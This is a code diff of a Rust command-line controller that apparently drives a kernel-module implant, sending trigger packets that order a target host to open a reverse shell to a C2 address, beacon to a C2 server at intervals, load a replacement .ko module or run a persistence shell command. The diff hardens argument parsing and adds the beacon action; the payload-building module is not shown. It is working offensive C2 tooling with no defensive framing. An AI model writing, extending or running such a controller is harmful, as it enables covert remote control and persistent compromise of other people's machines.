@@ -1,55 +1,111 @@
 mod trigger;
 
 use std::net::Ipv4Addr;
+use std::process::exit;
 use std::str::FromStr;
 
-use trigger::{revshell_payload, send_trigger, ActionKind, DEFAULT_PORT};
+use trigger::{
+    beacon_payload, revshell_payload, send_trigger, ActionKind, DEFAULT_BEACON_INTERVAL,
+    DEFAULT_PORT,
+};
 
-fn hex_decode(s: &str) -> Vec<u8> {
+fn decode_hex(s: &str) -> Result<Vec<u8>, String> {
     let b = s.as_bytes();
+    if b.len() % 2 != 0 {
+        return Err("hex payload must have even length".into());
+    }
     let mut out = Vec::with_capacity(b.len() / 2);
     let mut i = 0;
-    while i + 1 < b.len() {
-        let hi = (b[i] as char).to_digit(16);
-        let lo = (b[i + 1] as char).to_digit(16);
-        if let (Some(h), Some(l)) = (hi, lo) {
-            out.push(((h << 4) | l) as u8);
-        }
+    while i < b.len() {
+        let hi = (b[i] as char).to_digit(16).ok_or("bad hex digit")?;
+        let lo = (b[i + 1] as char).to_digit(16).ok_or("bad hex digit")?;
+        out.push(((hi << 4) | lo) as u8);
         i += 2;
     }
-    out
+    Ok(out)
+}
+
+fn parse_c2(s: &str) -> Result<(Ipv4Addr, u16), String> {
+    let (ip, port) = match s.split_once(':') {
+        Some((ip, p)) => {
+            let port: u16 = p.parse().map_err(|_| format!("bad port: {p}"))?;
+            (ip, port)
+        }
+        None => (s, DEFAULT_PORT),
+    };
+    let ip = Ipv4Addr::from_str(ip).map_err(|_| format!("bad ip: {ip}"))?;
+    Ok((ip, port))
+}
+
+fn usage(prog: &str) {
+    eprintln!("usage: {prog} <dst_ip> <action> [arg]");
+    eprintln!("  revshell [c2_ip[:port]]");
+    eprintln!("  beacon   [c2_ip[:port]] [interval_sec]");
+    eprintln!("  update   <path.ko>");
+    eprintln!("  persist  <shell command>");
+    eprintln!("  test     [hex payload]");
+}
+
+fn run() -> Result<(), String> {
+    let args: Vec<String> = std::env::args().collect();
+    if args.len() < 3 {
+        usage(&args[0]);
+        return Err("missing arguments".into());
+    }
+
+    let dst = Ipv4Addr::from_str(&args[1]).map_err(|_| "bad destination ip")?;
+
+    let (action, payload) = match args[2].as_str() {
+        "revshell" => {
+            let c2 = args.get(3).map(String::as_str).unwrap_or("127.0.0.1");
+            let (ip, port) = parse_c2(c2)?;
+            (ActionKind::RevShell, revshell_payload(ip, port))
+        }
+        "beacon" => {
+            let c2 = args.get(3).map(String::as_str).unwrap_or("127.0.0.1");
+            let (ip, port) = parse_c2(c2)?;
+            let interval = match args.get(4) {
+                Some(v) => {
+                    let n: u16 = v.parse().map_err(|_| format!("bad interval: {v}"))?;
+                    if n == 0 {
+                        return Err("interval must be > 0".into());
+                    }
+                    n
+                }
+                None => DEFAULT_BEACON_INTERVAL,
+            };
+            (ActionKind::BeaconStart, beacon_payload(ip, port, interval))
+        }
+        "update" => {
+            let path = args.get(3).ok_or("update requires path to .ko")?;
+            if path.is_empty() || path.len() > 200 {
+                return Err("bad module path".into());
+            }
+            (ActionKind::UpdateLkm, path.as_bytes().to_vec())
+        }
+        "persist" => {
+            let cmd = args[3..].join(" ");
+            if cmd.is_empty() {
+                return Err("persist requires a shell command".into());
+            }
+            (ActionKind::Persistence, cmd.into_bytes())
+        }
+        "test" => {
+            let payload = match args.get(3) {
+                Some(hex) => decode_hex(hex)?,
+                None => Vec::new(),
+            };
+            (ActionKind::Test, payload)
+        }
+        other => return Err(format!("unknown action: {other}")),
+    };
+
+    send_trigger(dst, action, &payload).map_err(|e| format!("send failed: {e}"))
 }
 
 fn main() {
-    let args: Vec<String> = std::env::args().collect();
-    if args.len() < 3 {
-        eprintln!("usage: {} <dst_ip> <action> [arg]", args[0]);
-        eprintln!("actions: revshell <c2_ip[:port]> | beacon | update | persist | test [hex]");
-        return;
-    }
-
-    let dst = Ipv4Addr::from_str(&args[1]).expect("bad destination ip");
-    let action = match args[2].as_str() {
-        "revshell" => ActionKind::RevShell,
-        "beacon" => ActionKind::BeaconStart,
-        "update" => ActionKind::UpdateLkm,
-        "persist" => ActionKind::Persistence,
-        _ => ActionKind::Test,
-    };
-
-    let payload = match action {
-        ActionKind::RevShell => {
-            let c2 = args.get(3).map(String::as_str).unwrap_or("127.0.0.1");
-            let (ip, port) = match c2.split_once(':') {
-                Some((ip, p)) => (Ipv4Addr::from_str(ip).expect("bad c2 ip"), p.parse().unwrap_or(DEFAULT_PORT)),
-                None => (Ipv4Addr::from_str(c2).expect("bad c2 ip"), DEFAULT_PORT),
-            };
-            revshell_payload(ip, port)
-        }
-        _ => args.get(3).map(|s| hex_decode(s)).unwrap_or_default(),
-    };
-
-    if let Err(e) = send_trigger(dst, action, &payload) {
-        eprintln!("send failed: {}", e);
+    if let Err(e) = run() {
+        eprintln!("error: {e}");
+        exit(1);
     }
 }
